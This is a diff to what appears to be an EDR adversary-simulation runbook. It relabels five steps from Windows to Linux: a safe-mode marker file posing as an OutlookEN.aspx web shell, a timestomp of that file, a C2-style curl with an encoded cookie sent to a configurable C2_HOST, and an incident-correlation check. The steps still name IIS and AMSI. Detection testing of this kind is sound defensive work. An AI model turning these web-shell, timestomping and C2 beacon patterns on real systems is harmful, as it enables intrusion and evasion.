@@ -41,7 +41,7 @@ alert is within the MTTD budget.
 
 ### 1. Drop the OutlookEN.aspx web shell into the IIS web root
 
-`id: step-01` · identity `www-data` · [`T1505.003`](https://attack.mitre.org/techniques/T1505/003/) · platforms `windows`
+`id: step-01` · identity `www-data` · [`T1505.003`](https://attack.mitre.org/techniques/T1505/003/) · platforms `linux`
 
 ```bash
 mkdir -p "${WEBROOT:-/var/www/html}"; printf '%s\n' '<%-- CortexSim SAFE-MODE marker SIM-EDR-014 NET-STAR OutlookEN.aspx --%>' > "${WEBROOT:-/var/www/html}/OutlookEN.aspx"; echo cortexsim-edr-014-webshell-dropped
@@ -54,7 +54,7 @@ mkdir -p "${WEBROOT:-/var/www/html}"; printf '%s\n' '<%-- CortexSim SAFE-MODE ma
 
 ### 2. Reflective fileless .NET load + web-shell command execution under the worker
 
-`id: step-02` · identity `www-data` · [`T1620`](https://attack.mitre.org/techniques/T1620/) · platforms `windows` · descends from `step-01` via `process_lineage`
+`id: step-02` · identity `www-data` · [`T1620`](https://attack.mitre.org/techniques/T1620/) · platforms `linux` · descends from `step-01` via `process_lineage`
 
 ```bash
 whoami; hostname; id; echo cortexsim-edr-014-w3wp-command-lineage-and-reflective-load
@@ -69,7 +69,7 @@ whoami; hostname; id; echo cortexsim-edr-014-w3wp-command-lineage-and-reflective
 
 ### 3. In-memory .NET evasion (AMSI/CLR co-load) and timestomp the web-shell artifact
 
-`id: step-03` · identity `www-data` · [`T1562.001`](https://attack.mitre.org/techniques/T1562/001/) · platforms `windows` · descends from `step-02` via `process_lineage`
+`id: step-03` · identity `www-data` · [`T1562.001`](https://attack.mitre.org/techniques/T1562/001/) · platforms `linux` · descends from `step-02` via `process_lineage`
 
 ```bash
 touch -t 202001010000.00 "${WEBROOT:-/var/www/html}/OutlookEN.aspx" 2>/dev/null || true; echo cortexsim-edr-014-amsi-clr-coload-and-timestomp
@@ -82,7 +82,7 @@ touch -t 202001010000.00 "${WEBROOT:-/var/www/html}/OutlookEN.aspx" 2>/dev/null 
 
 ### 4. STAR-delimited cookie C2 request to the authorised host
 
-`id: step-04` · identity `www-data` · [`T1071.001`](https://attack.mitre.org/techniques/T1071/001/) · platforms `windows` · descends from `step-02` via `network_session`
+`id: step-04` · identity `www-data` · [`T1071.001`](https://attack.mitre.org/techniques/T1071/001/) · platforms `linux` · descends from `step-02` via `network_session`
 
 ```bash
 curl -s --max-time 5 -H 'Cookie: sid=R2ppcA==STARQUJD==STARUEtDUzc=' "http://${C2_HOST:-127.0.0.1}/owa/OutlookEN.aspx" -o /dev/null 2>/dev/null || true; echo cortexsim-edr-014-star-cookie-c2
@@ -94,7 +94,7 @@ curl -s --max-time 5 -H 'Cookie: sid=R2ppcA==STARQUJD==STARUEtDUzc=' "http://${C
 
 ### 5. Correlation stitches the NET-STAR chain into one incident
 
-`id: step-05` · identity `www-data` · [`T1505.003`](https://attack.mitre.org/techniques/T1505/003/) · platforms `windows` · descends from `step-04` via `shared_entity`
+`id: step-05` · identity `www-data` · [`T1505.003`](https://attack.mitre.org/techniques/T1505/003/) · platforms `linux` · descends from `step-04` via `shared_entity`
 
 ```bash
 echo cortexsim-edr-014-cr-edr-0014-stitched-net-star-incident
